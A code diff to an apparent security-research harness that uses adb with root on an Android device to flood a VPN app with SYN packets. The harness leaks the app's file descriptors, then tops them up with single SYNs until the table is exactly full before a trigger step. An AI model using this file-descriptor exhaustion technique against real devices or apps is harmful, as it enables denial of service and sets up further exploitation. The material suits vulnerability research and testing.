@@ -622,7 +622,7 @@ def fd():
         up = start_vpn()
         time.sleep(5)
         p = pid()
-        lim = root(f"grep -i 'open files' /proc/{p}/limits")
+        lim = adb(f"su 0 grep -i \"open files\" /proc/{p}/limits")
         m = re.search(r"open files\s+(\d+)\s+(\d+)", lim)
         soft = int(m.group(1)) if m else 32768
         fd0 = fdcount(p)
@@ -656,11 +656,24 @@ def fd():
             series.append((round(time.time() - t), c))
             if c > best:
                 best, best_t = c, time.time()
-            if not alive or c >= soft or (time.time() - best_t > 90 and time.time() - t > 120) or fl.poll() is not None:
+            if not alive or c >= soft - 1500 or (time.time() - best_t > 90 and time.time() - t > 120) or fl.poll() is not None:
                 break
         if fl.poll() is None:
             adb("pkill -f synflood"); time.sleep(2); fl.kill()
         th.join(5)
+        # phase 2: single SYNs (one socket, closed at once: about one leaked fd each) until the table is exactly full
+        topups = []
+        for k in range(12):
+            c = fdcount(p)
+            if pid() != p or c < 0 or c >= soft or c < soft - 3000:  # no top-up when the flood did not leak
+                break
+            n = soft - c if soft - c < 400 else int((soft - c) * 0.9)
+            adb(f"{D}/synflood {n} 1 0 120 443", 180)
+            time.sleep(4)
+            topups.append((n, fdcount(p)))
+        best = max(best, fdcount(p))
+        trig["topups"] = topups
+        trig["fd_before_trigger"] = fdcount(p)
         trig.update(fd_series=series[::max(1, len(series) // 40)], fd_max=best, soft_limit=soft,
                     flood=[l.strip() for l in out if l.startswith(("START", "DONE"))] + [l.strip() for l in out if l.startswith("PROGRESS")][-2:],
                     alive_after_flood=pid() == p)
